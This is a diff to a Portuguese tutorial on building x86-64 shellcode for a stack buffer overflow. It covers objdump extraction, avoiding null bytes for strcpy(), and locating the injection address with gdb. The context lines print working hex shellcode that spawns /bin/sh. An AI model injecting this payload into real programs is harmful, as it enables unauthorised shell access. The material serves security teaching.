@@ -487,6 +487,11 @@ $ ps
 $ 
 ```
 
+Para montar o código hexadecimal a ser injetado no *buffer* é preciso extrair
+os *bytes* na seção ou seguimento de texto `.text`.
+Isso pode ser feito com o programa `objdump` usando a opção de *disassemble*
+`-D`.
+
 ```console
 term@sec$ objdump -D shell
 
@@ -518,7 +523,13 @@ Disassembly of section .data:
 	...
 ```
 
-Por questões de retrocompatibilidade, o registrador `rax` por ter seus *bytes* menos significativos acessados utilizando nomes de outros registradores.
+1. Existência de *bytes* nulos inviabiliza a passagem do *shellcode* pela
+   função `strcpy()`; e
+1. Para referênciar endereços no segmento de dados `.data` é necessário
+   recalcular com base no novo local onde será inserido no programa alvo.
+
+O registrador `rax` pode ter seus *bytes* menos significativos acessados
+utilizando os nomes de registradores de arquiteturas anteriores.
 
 ```
  rax (64 bits)
@@ -587,6 +598,8 @@ term@sec$ objdump -d shell | ./extract.awk
 \x48\x31\xc0\x50\x68\x2f\x2f\x62\x69\xc7\x44\x24\x04\x6e\x2f\x73\x68\xb0\x3b
 \x48\x89\xe7\x48\x31\xf6\x48\x31\xd2\x0f\x05\xb0\x3c\x48\x31\xff\x0f\x05
 ```
+
+Procurar o endereço onde inserir o *shellcode*.
 
 ```gdb
 (gdb) x/32x ($rsp - 550)
